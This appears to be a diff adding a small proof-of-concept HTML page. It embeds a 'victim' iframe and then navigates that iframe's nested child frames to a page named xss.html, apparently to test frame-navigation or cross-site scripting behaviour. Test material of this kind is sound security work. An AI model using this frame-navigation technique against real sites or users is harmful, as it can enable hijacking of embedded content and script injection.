@@ -1,0 +1,21 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>First HTML Page</title>
+</head>
+<body>
+    <iframe id="hello" src="./Second.html" width="2000" height="1000"></iframe>
+    <script>
+        const victimFrame = document.getElementById('hello');
+        victimFrame.addEventListener('load', () => {
+            victimFrame.contentWindow.frames[0].location.href = './First.html';
+            // Wait for First.html to load, then navigate its inner iframe to xss.html
+            setTimeout(() => {
+                victimFrame.contentWindow.frames[0].frames[0].location.href = './xss.html';
+            }, 1000);
+        });
+    </script>
+</body>
+</html>
